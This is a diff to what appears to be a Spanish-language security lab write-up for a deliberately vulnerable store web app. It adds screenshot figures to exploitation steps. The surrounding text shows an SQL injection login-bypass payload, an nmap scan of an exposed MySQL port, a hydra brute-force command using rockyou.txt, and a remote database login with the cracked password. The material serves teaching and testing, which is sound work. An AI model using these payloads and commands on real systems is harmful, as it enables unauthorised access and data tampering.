@@ -391,11 +391,21 @@ $sql = "SELECT id, nombre, descripcion, precio, imagen FROM productos
  
 1. Abrir `http://<IP-de-la-VM>/login.php`.
 2. En el campo **Correo** escribir la carga maliciosa, y en **Contraseña** cualquier texto:
+
+![Bypass de login con inyección SQL](public/assets/evidencias/bypass_login_1.png)
+
+*Figura 1. Acceso al panel de administrador usando un comando de SQL sin la contraseña.*
+
 ```
 Correo:     admin@eltornillo.local' -- -
 Contraseña: loquesea
 ```
 3. Pulsar **Entrar**.
+
+![Acceso a panel del admin tras inyección SQL](public/assets/evidencias/bypass_login_2.png)
+
+*Figura 2. Entrada a panel del admin tras explotacion de vulnerabilidad.*
+
 4. **Qué pasa por dentro:** la consulta se arma como
 ```sql
 SELECT id, nombre, rol FROM usuarios
@@ -497,6 +507,11 @@ services:
 ```bash
 nmap -sV -p 3306 <IP-de-la-VM>
 ```
+
+![Escaneo del puerto 3306 con nmap](public/assets/evidencias/escaneo_nmap.png)
+
+*Figura 3. `nmap -sV` muestra MySQL 8.0 expuesto en el puerto 3306.*
+
 2. **Qué pasa:** la salida muestra `3306/tcp open  mysql  MySQL 8.0.x`. Que el puerto responda desde otro equipo **ya es la falla**: una base de datos nunca debería verse desde la red.
 **Paso 2 — Obtener la contraseña de la cuenta (fuerza bruta)**
  
@@ -513,6 +528,11 @@ hydra -l ferreteria_app -P /usr/share/wordlists/rockyou.txt <IP-de-la-VM> mysql
 ```bash
 mysql -h <IP-de-la-VM> -u ferreteria_app -pferreteria ferreteria
 ```
+
+![Conexión remota a la base de datos](public/assets/evidencias/mysql_conexion.png)
+
+*Figura 4. Acceso directo a la base `ferreteria` desde otro equipo.*
+
 2. **Qué pasa:** se obtiene una consola SQL sobre la base `ferreteria`, **sin pasar por la aplicación web**.
 **Paso 4 — Leer y modificar los datos (impacto)**
  
